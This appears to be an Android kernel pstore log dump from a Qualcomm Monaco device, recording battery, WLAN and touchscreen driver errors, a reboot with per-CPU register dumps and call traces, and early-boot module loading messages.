+[-] PS| [   31.377936][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   31.698794][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   32.299824][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   32.321419][   T98] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   32.759263][   T83] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   32.759571][   T83] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   32.759582][   T83] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   33.378446][    T1] init: Control message: Could not find 'android.hardware.sensors@2.1::ISensors/default' for ctl.interface_start from pid: 542 (/system/bin/hwservicemanager)
+[-] PS| [   33.380058][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   33.380385][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   33.601402][   T98] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   34.380848][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   34.381403][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   35.304610][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   35.381918][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   35.382559][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   35.905574][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   36.382529][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   36.383371][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   36.506594][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   37.107582][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   37.383248][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 539 (/system/bin/servicemanager)
+[-] PS| [   37.638426][  T276] icnss2_qmi: Invalid Hang Data details, Offset:0x0, Length:0x0
+[-] PS| [   37.708477][  T919] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   39.438202][  T350] wlan_pld:pld_get_user_msi_assignment:2241:: Not supported on type 1
+[-] PS| [   39.438226][  T350] [kworke][0x3546926e7861][20:02:17.436434] qca_cld3_wlan: [350:E:TXRX] hif_print_hal_shadow_register_cfg: CONFIG_SHADOW_V2 not defined
+[-] PS| [   39.690778][  T350] [kworke][0x354692b875ad][20:02:17.688985] qca_cld3_wlan: [350:E:QDF] __cds_get_context: Module ID 66 context is Null (via hdd_update_ol_config)
+[-] PS| [   39.736977][  T350] [kworke][0x354692c5fe8c][20:02:17.735183] qca_cld3_wlan: [350:E:QDF] __cds_get_context: Module ID 66 context is Null (via cds_open)
+[-] PS| [   39.748231][  T350] [kworke][0x354692c94a53][20:02:17.746434] qca_cld3_wlan: [350:F:WMA] WMA --> wmi_unified_attach - success
+[-] PS| [   39.764893][  T350] [kworke][0x354692ce2c09][20:02:17.763097] qca_cld3_wlan: [350:E:QDF] htc_wait_target: Target Ready! TX resource : 2 size:2184, MaxMsgsPerHTCBundle = 1
+[-] PS| [   39.764928][  T350] [kworke][0x354692ce2f05][20:02:17.763136] qca_cld3_wlan: [350:E:QDF] htc_setup_target_buffer_assignments: SVS Index : 1 TX : 0x100 : alloc:2
+[-] PS| [   39.776040][ T1300] [kworke][0x354692d17030][20:02:17.774245] qca_cld3_wlan: [1300:E:QDF] Cannot malloc 0 bytes @ policy_mgr_init_dbs_hw_mode:1566
+[-] PS| [   39.777411][ T1300] [kworke][0x354692d1d724][20:02:17.775618] qca_cld3_wlan: [1300:E:WMA] wma_update_supported_bands: wrong supported band
+[-] PS| [   39.777574][ T1300] [kworke][0x354692d1e36c][20:02:17.775782] qca_cld3_wlan: [1300:E:TIF] get_sar_flag: failed to parse sar falg
+[-] PS| [   39.777597][ T1300] [kworke][0x354692d1e532][20:02:17.775805] qca_cld3_wlan: [1300:E:TIF] init_deinit_populate_twt_cap_ext2: Extraction of twt capability failed
+[-] PS| [   39.777614][ T1300] [kworke][0x354692d1e682][20:02:17.775823] qca_cld3_wlan: [1300:E:TIF] init_deinit_populate_dbs_or_sbs_cap_ext2: Extraction of twt capability failed
+[-] PS| [   39.777672][ T1300] [kworke][0x354692d1eacd][20:02:17.775880] qca_cld3_wlan: [1300:E:QDF] copy_fw_abi_version_tlv: copy_fw_abi_version_tlv: INIT_CMD version: 1, 0, 0x5f414351, 0x4c4d, 0x0, 0x0
+[-] PS| [   39.794085][    T8] [kworke][0x354692d6b9b2][20:02:17.792292] qca_cld3_wlan: [8:E:QDF] ready_extract_init_status_tlv: ready_extract_init_status_tlv:0
+[-] PS| [   39.796121][    T8] [kworke][0x354692d75278][20:02:17.794329] qca_cld3_wlan: [8:E:HDD] __wlan_hdd_validate_mac_address: MAC is all zero (via hdd_update_tgt_cfg)
+[-] PS| [   39.823821][  T350] [kworke][0x354692df6fe5][20:02:17.822028] qca_cld3_wlan: [350:E:WMI] send_action_oui_cmd_tlv: Invalid action id
+[-] PS| [   39.826971][  T350] [kworke][0x354692e05c21][20:02:17.825178] qca_cld3_wlan: [350:E:QDF] Cannot malloc 0 bytes @ hdd_init_channel_avoidance:12616
+[-] PS| [   43.865205][ T2292] bt_gpio_sw_ctrl not configured
+[-] PS| [   49.893781][    T8] [kworke][0x35469e659ecc][20:02:27.891987] qca_cld3_wlan: [8:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| [   49.897388][ T1723] [schedu][0x35469e66ad58][20:02:27.895594] qca_cld3_wlan: [1723:E:SYS] Processing SYS MC STOP
+[-] PS| [   73.404447][  T472] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| [   73.406436][  T472] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [   73.461131][  T472] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [   73.603840][  T472] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [   73.603881][  T472] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [   74.112305][ T3029] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  100.902244][    T0] msm_rpm_flush_requests: Error: more than 24 requests are buffered
+[-] PS| [  366.693728][  T388] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  366.739467][ T1034] [vndbin][0x354808ff80eb][20:07:44.737668] qca_cld3_wlan: [1034:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  366.739598][ T1034] [vndbin][0x354808ff878c][20:07:44.737757] qca_cld3_wlan: [1034:E:QDF] __cds_get_context: Module ID 61 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  366.739616][ T1034] [vndbin][0x354808ff8c79][20:07:44.737822] qca_cld3_wlan: [1034:E:QDF] __cds_get_context: Module ID 71 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  366.768737][ T1034] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_shutdown event. response result: 1
+[-] PS| [  366.768777][ T1034] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  366.838384][  T472] bt541_ts_device[zinitix_panel_notifier_cb: 4122] [touch]zinitix_panel_notifier_cb(DRM_PANEL_EVENT_FPS_CHANGE)+
+[-] PS| [  366.838781][  T472] tag mismatch entry->tag:1 tag:2
+[-] PS| [  367.237871][  T388] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.241369][  T617] cma: cma_alloc: qseecom_region: alloc failed, req-size: 11 pages, ret: -4
+[-] PS| [  367.245685][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.246725][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.247747][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.248574][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.249722][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.250911][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.251796][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.252636][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.254111][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.287078][  T386] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  367.519501][ T1424] [kworke][0x354809e40763][20:07:45.517702] qca_cld3_wlan: [1424:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  367.583373][ T1034] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_shutdown event. response result: 1
+[-] PS| [  367.583414][ T1034] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  368.977373][ T1349] dwc3 4e00000.dwc3: request 0000000000000000 was not queued to ep0out
+[-] PS| [  374.726217][    T1] sysrq: Kill All Tasks
+[-] PS| [  374.731741][    T1] init: sync() after umount...
+[-] PS| [  374.731994][    T1] init: sync() after umount took0ms
+[-] PS| [  374.735647][ T1303] printk: rmt_storage: 4 output lines suppressed due to ratelimiting
+[-] PS| [  374.738374][  T899] adsprpc: fastrpc_pm_relax: ch type 1, tgid 588
+[-] PS| [  374.834040][    T1] QDL: qcom_dload_reboot:  cmd shell, 0
+[-] PS| [  374.834090][    T1] QDL: set_download_mode: mode = 0
+[-] PS| [  374.837977][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown++
+[-] PS| [  374.838140][    T1] bt541_ts_device[zinitix_shutdown_power_control: 1312] zinitix_shutdown_power down success
+[-] PS| [  374.838156][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown--
+[-] PS| [  374.838531][    T1] arm-smmu 59a0000.kgsl-smmu: disabling translation
+[-] PS| [  374.880283][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_driver_shutdown called 1
+[-] PS| [  374.897614][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_remove driver removed 1
+[-] PS| [  374.897722][    T1] arm-smmu c600000.apps-smmu: disabling translation
+[-] PS| [  374.901650][    T1] reboot: Restarting system with command 'shell'
+[-] PS| [  374.901720][    C1] VendorHooks: CPU1: stopping
+[-] PS| [  374.901737][    C1] CPU: 1 PID: 0 Comm: swapper/1 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  374.901754][    C1] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  374.901767][    C1] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  374.901781][    C1] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.901805][    C1] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  374.901818][    C1] sp : ffffffc0080f3d40
+[-] PS| [  374.901828][    C1] x29: ffffffc0080f3d80 x28: 000000000682aaab x27: 000000000025c8a5
+[-] PS| [  374.901855][    C1] x26: 00003546654d074b x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  374.901873][    C1] x23: 0000000000000001 x22: 000035481256c9d2 x21: ffffff8007128140
+[-] PS| [  374.901892][    C1] x20: ffffff806f2a4240 x19: ffffff80031c3600 x18: ffffffc0080f5020
+[-] PS| [  374.901912][    C1] x17: ffffff806f2983e8 x16: 000000578bd2c200 x15: 000000578bd2c200
+[-] PS| [  374.901930][    C1] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  374.901948][    C1] x11: 0000000000000000 x10: 00000000000203e4 x9 : ffffffd38c659500
+[-] PS| [  374.901967][    C1] x8 : 00000000000000e0 x7 : 000000574606ac85 x6 : ffffffd3859a7000
+[-] PS| [  374.901986][    C1] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 00000000000242e5
+[-] PS| [  374.902003][    C1] x2 : ffffff806f2a4240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  374.902022][    C1] Call trace:
+[-] PS| [  374.902033][    C1]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.902048][    C1]  do_idle+0x300/0x598
+[-] PS| [  374.902064][    C1]  cpu_startup_entry+0x84/0x90
+[-] PS| [  374.902077][    C1]  secondary_start_kernel+0x294/0x314
+[-] PS| [  374.902093][    C1]  __secondary_switched+0x9c/0xa0
+[-] PS| [  374.902114][    C3] VendorHooks: CPU3: stopping
+[-] PS| [  374.902127][    C3] CPU: 3 PID: 0 Comm: swapper/3 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  374.902142][    C3] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  374.902153][    C3] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  374.902166][    C3] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.902179][    C3] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  374.902191][    C3] sp : ffffffc008213d40
+[-] PS| [  374.902201][    C3] x29: ffffffc008213d80 x28: 000000000682aaab x27: 000000000025c8a5
+[-] PS| [  374.902222][    C3] x26: 00003546654d074b x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  374.902242][    C3] x23: 0000000000000003 x22: 000035481256c9e0 x21: ffffff8007128140
+[-] PS| [  374.902260][    C3] x20: ffffff806f2de240 x19: ffffff80031c5a00 x18: ffffffc0080f9020
+[-] PS| [  374.902279][    C3] x17: ffffff806f2d23e8 x16: 000000578c0fcb00 x15: ffffff806f2d2b88
+[-] PS| [  374.902298][    C3] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  374.902316][    C3] x11: 0000000000000000 x10: 000000000001e630 x9 : ffffffd38c659500
+[-] PS| [  374.902335][    C3] x8 : 00000000000000e0 x7 : 0000005747eef485 x6 : ffffffd3859a7000
+[-] PS| [  374.902354][    C3] x5 : 0000005749d73c85 x4 : 0000000000000001 x3 : 0000000000019603
+[-] PS| [  374.902373][    C3] x2 : ffffff806f2de240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  374.902393][    C3] Call trace:
+[-] PS| [  374.902401][    C3]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.902414][    C3]  do_idle+0x300/0x598
+[-] PS| [  374.902426][    C3]  cpu_startup_entry+0x84/0x90
+[-] PS| [  374.902438][    C3]  secondary_start_kernel+0x294/0x314
+[-] PS| [  374.902451][    C3]  __secondary_switched+0x9c/0xa0
+[-] PS| [  374.902465][    C2] VendorHooks: CPU2: stopping
+[-] PS| [  374.902480][    C2] CPU: 2 PID: 0 Comm: swapper/2 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  374.902494][    C2] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  374.902504][    C2] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  374.902517][    C2] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.902530][    C2] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  374.902542][    C2] sp : ffffffc00820bd40
+[-] PS| [  374.902552][    C2] x29: ffffffc00820bd80 x28: 000000000682aaab x27: 000000000025c8a5
+[-] PS| [  374.902571][    C2] x26: 00003546654d074b x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  374.902590][    C2] x23: 0000000000000002 x22: 000035481256c9d9 x21: ffffff8007128140
+[-] PS| [  374.902609][    C2] x20: ffffff806f2c1240 x19: ffffff80031c1200 x18: ffffffc0080f7020
+[-] PS| [  374.902627][    C2] x17: 00000000000003e7 x16: 000000000000c83c x15: 0000000000000000
+[-] PS| [  374.902645][    C2] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  374.902663][    C2] x11: 0000000000000000 x10: 000000000001e618 x9 : ffffffd38c659500
+[-] PS| [  374.902682][    C2] x8 : 00000000000000e0 x7 : 0000005749d73c85 x6 : ffffffd3859a7000
+[-] PS| [  374.902701][    C2] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000001a601
+[-] PS| [  374.902719][    C2] x2 : ffffff806f2c1240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  374.902737][    C2] Call trace:
+[-] PS| [  374.902747][    C2]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  374.902760][    C2]  do_idle+0x300/0x598
+[-] PS| [  374.902772][    C2]  cpu_startup_entry+0x84/0x90
+[-] PS| [  374.902784][    C2]  secondary_start_kernel+0x294/0x314
+[-] PS| [  374.902796][    C2]  __secondary_switched+0x9c/0xa0
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 590 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <7>[    0.918330][    T1]     buildvariant=user
+[-] PS| <14>[    0.921063][    T1] init: init first stage started!
+[-] PS| <14>[    0.942951][    T1] init: Loading module /lib/modules/qcom_ipc_logging.ko with args ''
+[-] PS| <5>[    0.943255][    T1] qcom_ipc_logging: module verification failed: signature and/or required key missing - tainting kernel
+[-] PS| <14>[    1.006926][    T1] init: Loaded kernel module /lib/modules/qcom_ipc_logging.ko
+[-] PS| <14>[    1.007220][    T1] init: Loading module /lib/modules/qcom-mpm.ko with args ''
+[-] PS| <14>[    1.010058][    T1] init: Loaded kernel module /lib/modules/qcom-mpm.ko
+[-] PS| <14>[    1.010679][    T1] init: Loading module /lib/modules/qcom-scm.ko with args ''
+[-] PS| <6>[    1.014256][    T1] qcom-scm: __get_convention: qcom_scm: convention: smc arm 64
+[-] PS| <3>[    1.015085][    T1] qtee shmbridge registered default bridge with size 4194304 bytes
+[-] PS| <4>[    1.016833][    T1] shmbridge is enabled
+[-] PS| <3>[    1.017094][    T1] qcom-scm: scm_mem_protection_init_do: SCM call failed -5, resp 0
+[-] PS| <3>[    1.017104][    T1] MEM protection Not enabled, -5
+[-] PS| <14>[    1.017680][    T1] init: Loaded kernel module /lib/modules/qcom-scm.ko
+[-] PS| <14>[    1.018021][    T1] init: Loading module /lib/modules/pinctrl-msm.ko with args ''
+[-] PS| <14>[    1.020086][    T1] init: Loaded kernel module /lib/modules/pinctrl-msm.ko
+[-] PS| <14>[    1.020460][    T1] init: Loading module /lib/modules/pinctrl-monaco.ko with args ''
+[-] PS| <3>[    1.046470][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.046504][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.050357][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.050389][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.060382][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.060416][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.062810][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.062842][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.077366][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.077396][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.080024][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.080056][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.087100][    T1] v0.15, id=517, ver=1.0, raw_id=421, raw_ver=0,hw_plat=34, hw_plat_ver=65536
+[-] PS| <6>[    1.087100][    T1]  accessory_chip=0, hw_plat_subtype=0, pmic_model=65602, pmic_die_revision=131073 foundry_id=7 serial_number=2682093721 > num_pmics=1 chip_family=0x79 raw_device_family=0x9 raw_device_number=0x5 nproduct_id=0x435 num_clusters=0x1 ncluster_array_offset=0xb0 num_subset_parts=0xc nsubset_parts_array_offset=0xb4 > 
+[-] PS| <6>[    1.087100][    T1] modem_supported=0x0
+[-] PS| <3>[    1.088672][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.088706][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.098993][    T1] Minidump: Enabled with max number of regions 200
+[-] PS| <3>[    1.100022][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.100054][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.104601][    T1] msm_watchdog f017000.qcom,wdt: QCOM Apps Watchdog Initialized
+[-] PS| <3>[    1.105555][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.105589][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.110413][    T1] MSM Memory Dump apps data table set up
+[-] PS| <6>[    1.110570][    T1] MSM Memory Dump base table set up in IMEM
+[-] PS| <3>[    1.111622][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.111664][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.115021][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.115054][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.119133][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.119164][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.123692][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.123725][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.129077][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.129108][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <4>[    1.130961][    T1] Kernel module BTF mismatch detected, BTF debug info may be unavailable for some modules
+[-] PS| <3>[    1.137993][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.138859][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.145099][    T1] display_panel_ibb: supplied by regulator-dummy
+[-] PS| <3>[    1.146282][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.146319][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.149882][    T1] qcom_dma_iommu soc:dma_dev: assigned reserved memory node linux,cma
+[-] PS| <6>[    1.151100][    T1] DMA preallocated 256 KiB GFP_KERNEL pool for atomic allocations
+[-] PS| <3>[    1.152035][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.152077][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.170954][    T1] qcom_system_heap_create: DMA-BUF Heap: Created 'qcom,system'
+[-] PS| <6>[    1.171015][    T1] qcom_system_heap_create: DMA-BUF Heap: Created 'system'
+[-] PS| <6>[    1.171472][    T1] qcom_system_heap_create: DMA-BUF Heap: Created 'qcom,system-uncached'
+[-] PS| <6>[    1.171548][    T1] qcom_secure_system_heap_create: DMA-BUF Heap: Created 'qcom,secure-pixel'
+[-] PS| <6>[    1.171597][    T1] qcom_secure_system_heap_create: DMA-BUF Heap: Created 'qcom,secure-non-pixel'
+[-] PS| <6>[    1.172206][    T1] platform soc:qcom,dma-heaps:qcom,qseecom: assigned reserved memory node qseecom_region
+[-] PS| <6>[    1.172686][    T1] platform soc:qcom,dma-heaps:qcom,qseecom_ta: assigned reserved memory node qseecom_ta_region
+[-] PS| <6>[    1.173034][    T1] platform soc:qcom,dma-heaps:qcom,user_contig: assigned reserved memory node user_contig_region
+[-] PS| <6>[    1.173339][    T1] platform soc:qcom,dma-heaps:qcom,display: assigned reserved memory node non_secure_display_region
+[-] PS| <6>[    1.173411][    T1] qcom_dma_heap_probe: DMA-BUF Heap: Created qcom,qseecom
+[-] PS| <6>[    1.173542][    T1] qcom_dma_heap_probe: DMA-BUF Heap: Created qcom,qseecom-ta
+[-] PS| <6>[    1.173594][    T1] qcom_dma_heap_probe: DMA-BUF Heap: Created qcom,user-contig
+[-] PS| <6>[    1.173655][    T1] qcom_dma_heap_probe: DMA-BUF Heap: Created qcom,display
+[-] PS| <3>[    1.174745][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.174780][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.176653][   T10] spmi spmi-0: PMIC arbiter version v5 (0x50020000)
+[-] PS| <3>[    1.183785][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.183822][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.186647][    T1] rtc-pm8xxx 1c40000.qcom,spmi:qcom,pm5100@0:rtc@6400: registered as rtc0
+[-] PS| <6>[    1.186719][    T1] rtc-pm8xxx 1c40000.qcom,spmi:qcom,pm5100@0:rtc@6400: setting system clock to 1970-02-05T07:23:06 UTC (3050586)
+[-] PS| <3>[    1.187567][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.187605][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.189210][    T1] QDL: msm_enable_dump_mode: enable = 1
+[-] PS| <3>[    1.189240][    T1] QDL: set_download_mode: mode = 16
+[-] PS| <6>[    1.189544][    T1] qcom_dload_probe: Current dump mode: 0x10
+[-] PS| <3>[    1.190345][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.190380][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.210482][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.210518][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.212295][    T1] : msg_ram: 4000, msg_ram_size: 319569680
+[-] PS| <6>[    1.214213][   T65] qcom_smd_rpm_probe: RPM-SMD running version 0
+[-] PS| <3>[    1.216631][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.216667][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <3>[    1.221009][   T10] regulator_proxy_consumer_add: regulator_get(proxy) failed for qcom,gdsc, ret=-517
+[-] PS| <3>[    1.221045][   T10] gdsc 5f03000.qcom,gdsc: failed to register proxy consumer, ret=-517
+[-] PS| <6>[    1.227400][    T1] NET: Registered PF_QIPCRTR protocol family
+[-] PS| <6>[    1.234386][   T10] pm5100_l3_level: Bringing 1uV into 16-16uV
+[-] PS| <6>[    1.236340][   T10] pm5100_l3_level_ao: Bringing 1uV into 16-16uV
